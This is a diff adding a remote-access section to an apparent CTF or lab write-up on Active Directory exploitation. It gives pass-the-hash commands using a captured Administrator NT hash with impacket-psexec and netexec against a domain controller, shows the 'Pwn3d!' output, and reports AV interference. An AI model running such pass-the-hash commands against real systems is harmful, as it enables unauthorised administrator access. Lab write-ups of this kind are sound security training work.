@@ -480,7 +480,43 @@ certipy auth -pfx administrator.pfx -domain standoff.stf -dc-ip 10.124.249.4
 aad3b435b51404eeaad3b435b51404ee:2025795511c87497c788b762fe6321ac
 ```
 
-
 ## Obtain remote access
+
+- The final step in the exploiting is actually using the Administrator NT hash, and landing a
+shell on  the target.
+- To achieve this, a number of methods were attempted.
+
+### `impacket-psexec`
+
+- The command below is supposed to help execute `cmd.exe` on the target.
+
+```
+impacket-psexec -hashes "aad3b435b51404eeaad3b435b51404ee:2025795511c87497c788b762fe6321ac" "standoff.stf/Administrator@10.124.249.4" cmd.exe
+```
+
+![impacket-psexec for remote access](./20.png)
+
+- `psexec` returns an error about performing uninstallation, which from google search is due to AV/EDR on the target detecting the `psexec` binary before the service could run or establish a connection pipe.
+- Impacket script panicked and attempted to run its built-in cleanup sequence to erase the service configuration and output the error about performing the uninstallation.
+
+
+### `netexec smb`
+
+- Trying `nxc smb` outputs that the hash is correct, but it is unable to retrieve the output file for the command executed, which also suggests AV presence.
+- When `netexec` executes its commands via SMB, it stores the output in a file on the target, then reads that file from SMB to display its content to us.
+
+```
+nxc smb 10.124.249.4 -d standoff.stf -u Administrator -H "aad3b435b51404eeaad3b435b51404ee:2025795511c87497c788b762fe6321ac" -x 'whoami'
+```
+
+```
+SMB         10.124.249.4    445    CARBON           [*] Windows Server 2022 Build 20348 x64 (name:CARBON) (domain:standoff.stf) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB         10.124.249.4    445    CARBON           [+] standoff.stf\Administrator:2025795511c87497c788b762fe6321ac (Pwn3d!)
+SMB         10.124.249.4    445    CARBON           [-] wmiexec: Could not retrieve output file, it may have been detected by AV. If it is still failing, try the 'wmi' protocol or another exec method
+SMB         10.124.249.4    445    CARBON           [+] Executed command via wmiexec
+```
+
+![netexec smb for remote access](./21.png)
+
 
 ## Ref
